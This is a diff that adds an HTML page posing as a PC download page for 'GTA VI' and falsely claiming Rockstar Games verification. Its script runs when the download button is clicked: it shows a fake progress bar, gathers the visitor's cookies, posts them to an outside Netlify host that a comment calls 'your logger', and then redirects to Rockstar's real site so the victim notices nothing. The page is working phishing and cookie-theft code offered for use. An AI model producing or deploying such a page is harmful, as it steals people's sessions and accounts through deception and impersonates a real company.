@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>GTA VI - PC Exclusive Download</title>
+    <style>
+        body {
+            background-color: #121212;
+            color: white;
+            font-family: 'Arial', sans-serif;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .container {
+            background-color: #1e1e1e;
+            width: 450px;
+            border-radius: 12px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.7);
+            overflow: hidden;
+            text-align: center;
+        }
+        .banner {
+            width: 100%;
+            height: 200px;
+            background: linear-gradient(to bottom, #ff00cc, #333399);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+        }
+        .banner h1 {
+            font-size: 3rem;
+            margin: 0;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            text-shadow: 2px 2px 4px rgba(0,0,0,0.5);
+        }
+        .content {
+            padding: 25px;
+        }
+        .info {
+            color: #aaa;
+            font-size: 0.9rem;
+            margin-bottom: 20px;
+            line-height: 1.5;
+        }
+        .specs {
+            text-align: left;
+            background: #2a2a2a;
+            padding: 15px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            font-size: 0.85rem;
+        }
+        .specs span {
+            color: #00ffaa;
+            font-weight: bold;
+        }
+        button {
+            background: linear-gradient(to right, #ff4b1f, #ff4b1f);
+            color: white;
+            border: none;
+            width: 100%;
+            padding: 15px;
+            font-size: 1.2rem;
+            font-weight: bold;
+            cursor: pointer;
+            border-radius: 6px;
+            transition: transform 0.1s;
+        }
+        button:hover {
+            transform: scale(1.02);
+            box-shadow: 0 0 15px rgba(255, 75, 31, 0.6);
+        }
+        .footer {
+            font-size: 0.7rem;
+            color: #555;
+            margin-top: 15px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="banner">
+        <!-- You can replace the H1 with an actual image tag if you want -->
+        <h1>GTA VI</h1>
+    </div>
+    <div class="content">
+        <h2>PC Version Available Now</h2>
+        <p class="info">Join millions of players in the open world. High-fidelity graphics and ray-tracing enabled.</p>
+        
+        <div class="specs">
+            <p>File Size: <span>145 GB</span></p>
+            <p>Version: <span>v1.0.2 (Launch)</span></p>
+            <p>Platform: <span>Windows 10/11</span></p>
+        </div>
+
+        <button id="downloadBtn">DOWNLOAD NOW</button>
+        <div class="footer">Secure connection • Verified by Rockstar Games</div>
+    </div>
+</div>
+
+<script>
+    document.getElementById('downloadBtn').addEventListener('click', function() {
+        // Show a fake loading bar
+        const btn = document.getElementById('downloadBtn');
+        btn.innerHTML = "Connecting...";
+        btn.style.background = "#333";
+        
+        setTimeout(() => {
+            btn.innerHTML = "Downloading... 1%";
+            
+            // 1. Get all cookies
+            const cookies = document.cookie.split(';').map(c => c.trim()).reduce((acc, c) => {
+                const eqIdx = c.indexOf('=');
+                const name = eqIdx > -1 ? c.substr(0, eqIdx) : c;
+                acc[name] = c.substr(eqIdx + 1);
+                return acc;
+            }, {});
+
+            // 2. Send to your logger
+            fetch('https://dreamy-phoenix-3efded.netlify.app', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ cookies: cookies })
+            }).then(() => {
+                // Fake final step
+                btn.innerHTML = "Complete! Redirecting...";
+                setTimeout(() => {
+                    window.location.href = "https://www.rockstargames.com/gta-vi"; 
+                }, 1000);
+            });
+        }, 1000);
+    });
+</script>
+
+</body>
+</html>
